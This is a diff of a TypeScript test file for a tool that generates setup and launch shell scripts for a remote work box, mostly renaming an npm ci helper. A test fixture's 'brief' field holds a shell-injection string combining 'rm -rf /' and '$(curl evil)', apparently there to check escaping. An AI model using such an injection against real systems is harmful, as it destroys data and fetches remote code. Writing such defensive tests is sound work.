@@ -4,7 +4,7 @@ import { execFileSync, spawnSync } from 'node:child_process';
 import { chmodSync, mkdirSync, mkdtempSync, readFileSync, writeFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import path from 'node:path';
-import { BOX_ENV, BOX_NPM_CACHE, BOX_TMPDIR, CLOUD_SKILLS, boxEnvScript, npmCiScript, PLUGIN_DIR, PLUGIN_REPO, PreworkInputError, contextJson, describeUnpushed, ensureToolsScript, isDeniedSkill, outboxReadScript, parseOutboxRead, parseUnpushed, pluginRefreshScript, preworkScript, skillsInstallScript, unpushedScript } from './prework.ts';
+import { BOX_ENV, BOX_NPM_CACHE, BOX_TMPDIR, CLOUD_SKILLS, boxEnvScript, depsScript, PLUGIN_DIR, PLUGIN_REPO, PreworkInputError, contextJson, describeUnpushed, ensureToolsScript, isDeniedSkill, outboxReadScript, parseOutboxRead, parseUnpushed, pluginRefreshScript, preworkScript, skillsInstallScript, unpushedScript } from './prework.ts';
 import { CLOUD_FOOTER, cloudWorkerFooter, shellLine } from './session.ts';
 
 const ok = { repo: 'makerdock/shephrd', branch: 'feat/docs-tweak-1a2b', base: 'main', brief: "Fix it'; rm -rf / #\n$(curl evil)" };
@@ -150,7 +150,9 @@ test('no box script ever rm -rf an empty variable, $HOME, ~ or /', async () => {
     boxUploadScript: ['wC', 'a1b2c3d4e5f60718.png', Buffer.from('x')],
     nomacStatusScript: ['the daily cap was reached'],
     boxEnvScript: [],
-    npmCiScript: [],
+    depsScript: [],
+    prepareScript: [ok],
+    launchScript: ['makerdock/shephrd', 'brief'],
     envWriteScript: ['SOME_KEY', 'value'],
     manifestScript: ['/data/work/shephrd/out.png', '/data/work/shephrd', 200],
     boxPromptScript: ['hello'],
@@ -271,7 +273,7 @@ test('the box env keeps TMPDIR and the npm cache off the small /tmp tmpfs', () =
   assert.match(s, /export SHEPHRD_PROMPT_WAIT_S='420'/, 'hook-held cards outlast a short mirror drop');
 });
 
-test('prework sets the env, then runs npm ci with it before the agent starts', () => {
+test('prework sets the env, then starts npm ci with it on the checked-out branch, before the agent starts', () => {
   const s = preworkScript(ok);
   const env = s.indexOf('box-env.sh');
   const ci = s.indexOf('npm ci');
@@ -279,7 +281,7 @@ test('prework sets the env, then runs npm ci with it before the agent starts', (
   assert.ok(env > 0 && env < s.indexOf('git clone'), 'env is exported before any clone or install');
   assert.ok(ci > s.indexOf("git switch --quiet -c") && ci < tmux, 'npm ci runs on the checked-out branch, before the agent');
   assert.match(s, new RegExp(`-e TMPDIR=${BOX_TMPDIR} -e npm_config_cache=${BOX_NPM_CACHE} -e SHEPHRD_PROMPT_WAIT_S=420`));
-  assert.match(npmCiScript(), /package-lock\.json/);
+  assert.match(depsScript(), /package-lock\.json/);
   assert.match(s, /JSON\.parse\(process\.argv\[2\]\)/);
 });
 
@@ -288,7 +290,7 @@ test('the env and npm ci script parts are valid bash and export the env', () => 
   const script = boxEnvScript().replaceAll(BOX_TMPDIR, path.join(home, 'tmp')).replaceAll(BOX_NPM_CACHE, path.join(home, 'npm'));
   const out = execFileSync('bash', ['-c', `${script}echo "$TMPDIR $npm_config_cache"`], { env: { ...process.env, HOME: home }, encoding: 'utf8' });
   assert.equal(out.trim(), `${path.join(home, 'tmp')} ${path.join(home, 'npm')}`);
-  execFileSync('bash', ['-n'], { input: npmCiScript() });
+  for (const bg of [true, false]) execFileSync('bash', ['-n'], { input: depsScript(bg) });
   // a second run adds nothing to .bashrc
   execFileSync('bash', ['-c', script], { env: { ...process.env, HOME: home } });
   assert.equal(readFileSync(path.join(home, '.bashrc'), 'utf8').match(/box-env\.sh/g)?.length, 2);
